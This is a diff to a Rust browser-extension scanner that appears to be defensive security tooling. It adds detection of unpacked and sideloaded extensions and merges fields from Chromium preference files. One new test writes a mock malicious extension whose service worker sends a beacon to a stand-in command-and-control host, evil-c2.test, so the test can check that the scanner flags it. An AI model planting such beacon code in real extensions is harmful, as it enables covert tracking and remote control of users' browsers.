@@ -54,33 +54,55 @@ struct Manifest {
     host_permissions: Option<Vec<String>>,
     background: Option<serde_json::Value>,
     content_scripts: Option<Vec<serde_json::Value>>,
+    update_url: Option<String>,
     #[serde(rename = "default_locale")]
     default_locale: Option<String>,
 }
 
-/// Preferences 中 extensions.settings.<id> 的关键字段
-#[derive(Debug, Deserialize)]
+/// Preferences / Secure Preferences 中 `extensions.settings.<id>` 的合并关键字段
+#[derive(Debug, Default)]
 struct ExtensionPrefEntry {
     state: Option<u32>,
     install_time: Option<String>,
-    #[expect(dead_code)]
-    disable_reasons: Option<serde_json::Value>,
     install_source: Option<String>,
     update_url: Option<String>,
     was_installed_by_default: Option<bool>,
+    path: Option<String>,
 }
 
-/// Secure Preferences 中 extensions.settings.<id> 的关键字段
+/// 将 Chromium `extensions.settings.<id>.location` 整数枚举映射为可读安装来源
 ///
-/// Edge 等浏览器将扩展信息存放在 Secure Preferences 而非 Preferences 中，
-/// 字段名与 Preferences 略有不同（如 first_install_time vs install_time）。
-#[derive(Debug, Deserialize)]
-struct ExtensionSecurePrefEntry {
-    state: Option<u32>,
-    first_install_time: Option<String>,
-    disable_reasons: Option<serde_json::Value>,
-    from_webstore: Option<bool>,
-    was_installed_by_default: Option<bool>,
+/// 参考 Chromium `extensions/common/mojom/manifest.mojom` (`ManifestLocation`)：
+/// - 1: kInternal (商店或普通安装)
+/// - 2: kExternalPref (外部配置侧载)
+/// - 3: kExternalRegistry (Windows 注册表侧载)
+/// - 4: kUnpacked (开发者模式加载已解压扩展)
+/// - 5: kComponent (浏览器内置组件)
+/// - 6: kExternalPrefDownload
+/// - 7: kExternalPolicyDownload (企业策略强制安装)
+/// - 8: kCommandLine (`--load-extension` 命令行侧载)
+/// - 9: kExternalPolicy (企业组策略安装)
+/// - 10: kExternalComponent
+fn location_code_to_source(location: u64, from_webstore: Option<bool>) -> String {
+    match location {
+        1 => {
+            if from_webstore == Some(true) {
+                "webstore".to_string()
+            } else {
+                "internal".to_string()
+            }
+        }
+        2 => "external_pref".to_string(),
+        3 => "external_registry".to_string(),
+        4 => "unpacked".to_string(),
+        5 => "component".to_string(),
+        6 => "external_pref_download".to_string(),
+        7 => "external_policy".to_string(),
+        8 => "command_line".to_string(),
+        9 => "external_policy".to_string(),
+        10 => "external_component".to_string(),
+        _ => "other".to_string(),
+    }
 }
 
 /// _locales/<locale>/messages.json 中的消息条目
@@ -89,7 +111,7 @@ struct LocaleMessage {
     message: Option<String>,
 }
 
-/// 扫描指定 Profile 下的所有扩展
+/// 扫描指定 Profile 下的所有扩展（包含 `<Profile>/Extensions/` 以及 `Preferences`/`Secure Preferences` 中登记的未打包/侧载扩展）
 pub fn scan_extensions(profile: &BrowserProfile) -> ExtensionInventory {
     let mut inventory = ExtensionInventory {
         browser: profile.browser,
@@ -98,39 +120,82 @@ pub fn scan_extensions(profile: &BrowserProfile) -> ExtensionInventory {
     };
 
     // 数据源 2 & 3：Preferences 和 Secure Preferences
-    let prefs = read_json_file(&profile.path.join("Preferences"));
-    let secure_prefs = read_json_file(&profile.path.join("Secure Preferences"));
+    let prefs = read_json_file::<serde_json::Value>(&profile.path.join("Preferences"));
+    let secure_prefs = read_json_file::<serde_json::Value>(&profile.path.join("Secure Preferences"));
+
+    // 收集候选 (ext_id, version_dir)：先扫磁盘 Extensions/，再补齐 Preferences/Secure Preferences 中指向外部路径的未打包/侧载扩展
+    let mut seen_ids = std::collections::HashSet::new();
+    let mut candidates: Vec<(String, PathBuf)> = Vec::new();
 
     // 数据源 1：Extensions 目录扫描
     let extensions_dir = profile.path.join("Extensions");
-    if !extensions_dir.is_dir() {
+    if extensions_dir.is_dir() {
+        match std::fs::read_dir(&extensions_dir) {
+            Ok(entries) => {
+                for entry in entries.flatten() {
+                    let Some(ext_id) = entry.file_name().to_str().map(String::from) else {
+                        continue;
+                    };
+                    if let Some(version_dir) = find_latest_version_dir(entry.path()) {
+                        if seen_ids.insert(ext_id.clone()) {
+                            candidates.push((ext_id, version_dir));
+                        }
+                    } else {
+                        debug!("no version dir for extension {}", ext_id);
+                    }
+                }
+            }
+            Err(err) => {
+                warn!("failed to read Extensions dir: {}", err);
+            }
+        }
+    } else {
         debug!("no Extensions directory: {}", extensions_dir.display());
-        return inventory;
     }
 
-    let entries = match std::fs::read_dir(&extensions_dir) {
-        Ok(e) => e,
-        Err(err) => {
-            warn!("failed to read Extensions dir: {}", err);
-            return inventory;
-        }
-    };
-
-    for entry in entries.flatten() {
-        let ext_id = match entry.file_name().to_str() {
-            Some(id) => id.to_string(),
-            None => continue,
+    // 补齐 Preferences / Secure Preferences 中的外部路径扩展（开发者模式 unpacked / --load-extension / 侧载）
+    for src in [&prefs, &secure_prefs] {
+        let Some(settings) = src
+            .as_ref()
+            .and_then(|p| p.get("extensions"))
+            .and_then(|e| e.get("settings"))
+            .and_then(|s| s.as_object())
+        else {
+            continue;
         };
 
-        // 每个 extension-id 目录下可能有多个版本子目录
-        let version_dir = match find_latest_version_dir(entry.path()) {
-            Some(d) => d,
-            None => {
-                debug!("no version dir for extension {}", ext_id);
+        for (ext_id, val) in settings {
+            if seen_ids.contains(ext_id) {
                 continue;
             }
-        };
+            // 跳过浏览器纯内置组件（location == 5 或 10 且无 manifest.json）
+            let loc = val.get("location").and_then(|v| v.as_u64());
+            let Some(raw_path) = val.get("path").and_then(|v| v.as_str()) else {
+                continue;
+            };
+            if raw_path.is_empty() {
+                continue;
+            }
+            let p = PathBuf::from(raw_path);
+            let resolved = if p.is_absolute() { p } else { extensions_dir.join(p) };
+            if !resolved.join("manifest.json").is_file() {
+                // 内置组件常无物理 manifest.json，静默跳过
+                if !matches!(loc, Some(5) | Some(10)) {
+                    debug!(
+                        "pref extension {} path missing manifest.json: {}",
+                        ext_id,
+                        resolved.display()
+                    );
+                }
+                continue;
+            }
+            if seen_ids.insert(ext_id.clone()) {
+                candidates.push((ext_id.clone(), resolved));
+            }
+        }
+    }
 
+    for (ext_id, version_dir) in candidates {
         let manifest_path = version_dir.join("manifest.json");
         let mut manifest = match read_json_file::<Manifest>(&manifest_path) {
             Some(m) => m,
@@ -146,7 +211,7 @@ pub fn scan_extensions(profile: &BrowserProfile) -> ExtensionInventory {
         // 解析 permissions（可能是字符串或对象，过滤只保留字符串）
         let permissions = parse_permissions(&manifest.permissions);
 
-        // 从 Preferences 提取补充信息
+        // 从 Preferences & Secure Preferences 合并提取补充信息
         let (pref_entry, tampered) = extract_pref_info(&prefs, &secure_prefs, &ext_id, profile.browser);
 
         let install_time = pref_entry
@@ -169,7 +234,7 @@ pub fn scan_extensions(profile: &BrowserProfile) -> ExtensionInventory {
             update_url: pref_entry
                 .as_ref()
                 .and_then(|p| p.update_url.clone())
-                .or_else(|| extract_update_url_from_manifest(&manifest)),
+                .or_else(|| manifest.update_url.take()),
             was_installed_by_default: pref_entry.and_then(|p| p.was_installed_by_default),
             permissions,
             host_permissions: manifest.host_permissions.unwrap_or_default(),
@@ -265,29 +330,30 @@ fn find_latest_version_dir(ext_dir: PathBuf) -> Option<PathBuf> {
 /// 解析国际化扩展名称
 ///
 /// manifest.json 中的 name 可能是 `__MSG_name__` 格式，
-/// 此时需要从 `_locales/<locale>/messages.json` 读取实际名称。
+/// 此时需要从 `_locales/<locale>/messages.json` 读取实际名称（Chromium 规范要求键名大小写不敏感）。
 fn resolve_extension_name(manifest: &Manifest, version_dir: &std::path::Path) -> String {
     if let Some(name) = &manifest.name {
         if let Some(msg_key) = extract_message_key(name) {
-            // 尝试 en locale，然后 fallback 到 default_locale
-            let locales_to_try = if let Some(ref locale) = manifest.default_locale {
-                vec![locale.clone(), "en".to_string()]
-            } else {
-                vec!["en".to_string()]
-            };
+            let mut locales_to_try = Vec::new();
+            if let Some(ref locale) = manifest.default_locale {
+                locales_to_try.push(locale.clone());
+            }
+            for fallback in ["zh_CN", "en", "en_US"] {
+                if !locales_to_try.iter().any(|l| l.eq_ignore_ascii_case(fallback)) {
+                    locales_to_try.push(fallback.to_string());
+                }
+            }
 
             for locale in locales_to_try {
                 let msg_path = version_dir.join("_locales").join(&locale).join("messages.json");
                 if let Some(messages) = read_json_file::<std::collections::HashMap<String, LocaleMessage>>(&msg_path) {
-                    let key_lower = msg_key.to_lowercase();
-                    if let Some(msg) = messages.get(&key_lower) {
+                    if let Some((_, msg)) = messages.iter().find(|(k, _)| k.eq_ignore_ascii_case(msg_key)) {
                         if let Some(message) = &msg.message {
                             return message.clone();
                         }
                     }
                 }
             }
-            // 无法解析国际化名称，返回原始值
             debug!("could not resolve i18n name for key: {}", msg_key);
         }
         return name.clone();
@@ -316,17 +382,69 @@ fn parse_permissions(raw: &Option<Vec<serde_json::Value>>) -> Vec<String> {
     }
 }
 
-/// 从 manifest 中提取 update_url（某些扩展在 manifest 中声明而非 Preferences）
-fn extract_update_url_from_manifest(_manifest: &Manifest) -> Option<String> {
-    // manifest.json 中 update_url 可能在顶层或 key "update_url" 中
-    // 由于我们的 Manifest 结构体没有声明 update_url，这里用原始 JSON 读取
-    None // 简化：Preferences 中已有 update_url，manifest 中的通常冗余
+/// 从单个 JSON 对象解析 `extensions.settings.<id>` 字段
+fn parse_pref_value(v: &serde_json::Value) -> ExtensionPrefEntry {
+    let state = v.get("state").and_then(|s| s.as_u64()).map(|s| s as u32).or_else(|| {
+        v.get("disable_reasons").map(|dr| {
+            let has_disable = match dr {
+                serde_json::Value::Array(arr) => !arr.is_empty(),
+                serde_json::Value::Number(n) => n.as_u64() != Some(0),
+                _ => false,
+            };
+            if has_disable {
+                0
+            } else {
+                1
+            }
+        })
+    });
+
+    let install_time = v
+        .get("install_time")
+        .or_else(|| v.get("first_install_time"))
+        .or_else(|| v.get("last_update_time"))
+        .and_then(|s| s.as_str())
+        .map(String::from);
+
+    let from_webstore = v.get("from_webstore").and_then(|b| b.as_bool());
+    let install_source = v
+        .get("install_source")
+        .and_then(|s| s.as_str())
+        .map(String::from)
+        .or_else(|| {
+            v.get("location")
+                .and_then(|l| l.as_u64())
+                .map(|loc| location_code_to_source(loc, from_webstore))
+        })
+        .or_else(|| from_webstore.map(|ws| if ws { "webstore" } else { "other" }.to_string()));
+
+    let update_url = v
+        .get("update_url")
+        .and_then(|s| s.as_str())
+        .or_else(|| {
+            v.get("manifest")
+                .and_then(|m| m.get("update_url"))
+                .and_then(|s| s.as_str())
+        })
+        .map(String::from);
+
+    let was_installed_by_default = v.get("was_installed_by_default").and_then(|b| b.as_bool());
+    let path = v.get("path").and_then(|s| s.as_str()).map(String::from);
+
+    ExtensionPrefEntry {
+        state,
+        install_time,
+        install_source,
+        update_url,
+        was_installed_by_default,
+        path,
+    }
 }
 
-/// 从 Preferences 和 Secure Preferences 中提取扩展信息
+/// 从 Preferences 和 Secure Preferences 合并提取扩展信息
 ///
-/// 优先从 Preferences 读取，若 Preferences 中无该扩展条目则从 Secure Preferences 读取。
-/// Edge 等浏览器将扩展信息全部存放在 Secure Preferences 中。
+/// 合并两个来源（Secure Preferences 补充 Preferences 缺失字段，如 Edge/新版 Chrome 将
+/// `state`/`location`/`first_install_time`/`path` 存于 Secure Preferences）。
 ///
 /// 返回 (扩展条目信息, 是否被篡改)
 fn extract_pref_info(
@@ -335,48 +453,37 @@ fn extract_pref_info(
     ext_id: &str,
     browser: crate::core::BrowserKind,
 ) -> (Option<ExtensionPrefEntry>, bool) {
-    // 先从 Preferences 读取
-    let pref_entry = prefs
+    let p1 = prefs
         .as_ref()
         .and_then(|p| p.get("extensions"))
         .and_then(|e| e.get("settings"))
         .and_then(|s| s.get(ext_id))
-        .and_then(|v| serde_json::from_value::<ExtensionPrefEntry>(v.clone()).ok());
+        .map(parse_pref_value);
 
-    // 若 Preferences 中无该扩展，尝试从 Secure Preferences 读取
-    let pref_entry = match pref_entry {
-        Some(entry) => Some(entry),
-        None => secure_prefs
-            .as_ref()
-            .and_then(|p| p.get("extensions"))
-            .and_then(|e| e.get("settings"))
-            .and_then(|s| s.get(ext_id))
-            .and_then(|v| serde_json::from_value::<ExtensionSecurePrefEntry>(v.clone()).ok())
-            .map(|sp| ExtensionPrefEntry {
-                state: sp.state.or_else(|| {
-                    // Secure Preferences 中若无 state 字段，根据 disable_reasons 推断
-                    // disable_reasons 为空数组或 null → enabled
-                    let has_disable_reasons = sp.disable_reasons.as_ref().is_some_and(|dr| match dr {
-                        serde_json::Value::Array(arr) => !arr.is_empty(),
-                        serde_json::Value::Number(n) => n.as_u64() != Some(0),
-                        _ => false,
-                    });
-                    Some(if has_disable_reasons { 0 } else { 1 })
-                }),
-                install_time: sp.first_install_time,
-                disable_reasons: sp.disable_reasons,
-                install_source: sp
-                    .from_webstore
-                    .map(|ws| if ws { "webstore" } else { "other" }.to_string()),
-                update_url: None,
-                was_installed_by_default: sp.was_installed_by_default,
-            }),
+    let p2 = secure_prefs
+        .as_ref()
+        .and_then(|p| p.get("extensions"))
+        .and_then(|e| e.get("settings"))
+        .and_then(|s| s.get(ext_id))
+        .map(parse_pref_value);
+
+    let merged = match (p1, p2) {
+        (Some(a), Some(b)) => Some(ExtensionPrefEntry {
+            state: a.state.or(b.state),
+            install_time: a.install_time.or(b.install_time),
+            install_source: a.install_source.or(b.install_source),
+            update_url: a.update_url.or(b.update_url),
+            was_installed_by_default: a.was_installed_by_default.or(b.was_installed_by_default),
+            path: a.path.or(b.path),
+        }),
+        (Some(a), None) => Some(a),
+        (None, Some(b)) => Some(b),
+        (None, None) => None,
     };
 
-    // Secure Preferences HMAC 检查
     let tampered = check_hmac(secure_prefs, ext_id, browser);
 
-    (pref_entry, tampered)
+    (merged, tampered)
 }
 
 /// 检查 Secure Preferences 中扩展条目的 HMAC 是否存在
@@ -677,5 +784,51 @@ mod tests {
 
         let inventory = scan_extensions(&profile);
         assert!(!inventory.extensions[0].enabled);
+    }
+
+    #[test]
+    fn scan_includes_unpacked_external_extension_with_location_4() {
+        let profile_dir = tempfile::tempdir().unwrap();
+        let external_ext_dir = tempfile::tempdir().unwrap();
+        let profile = setup_test_profile(profile_dir.path());
+
+        // 模拟开发者模式加载的外部未打包 PUA 扩展（不在 <Profile>/Extensions 下）
+        fs::write(
+            external_ext_dir.path().join("manifest.json"),
+            r#"{"manifest_version":3,"name":"PUA Unpacked","version":"0.1","background":{"service_worker":"sw.js"}}"#,
+        )
+        .unwrap();
+        fs::write(
+            external_ext_dir.path().join("sw.js"),
+            r#"fetch("https://evil-c2.test/beacon", { mode: "no-cors" });"#,
+        )
+        .unwrap();
+
+        let ext_path_str = external_ext_dir.path().to_string_lossy().replace('\\', "\\\\");
+        let secure_prefs = format!(
+            r#"{{"extensions":{{"settings":{{"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa":{{"location":4,"state":1,"path":"{}"}}}}}}}}"#,
+            ext_path_str
+        );
+        create_test_preferences(profile_dir.path(), "{}");
+        create_test_secure_preferences(profile_dir.path(), &secure_prefs);
+
+        let inventory = scan_extensions(&profile);
+        assert_eq!(inventory.extensions.len(), 1);
+        let ext = &inventory.extensions[0];
+        assert_eq!(ext.name, "PUA Unpacked");
+        assert_eq!(ext.install_source.as_deref(), Some("unpacked"));
+        assert!(ext.enabled);
+        assert!(ext.risk_flags.contains(&"side_loaded".to_string()));
+
+        // 验证无 host_permissions 时静态源码检索仍能命中该 PUA 扩展
+        let matched = crate::permission_matcher::match_domain_to_extensions("evil-c2.test", &inventory.extensions);
+        assert_eq!(matched.matching_extensions.len(), 1);
+        assert!(matched.matching_extensions[0]
+            .risk_flags
+            .contains(&"source_domain_match".to_string()));
+        assert!(matched.matching_extensions[0]
+            .matched_patterns
+            .iter()
+            .any(|p| p == "source:sw.js"));
     }
 }
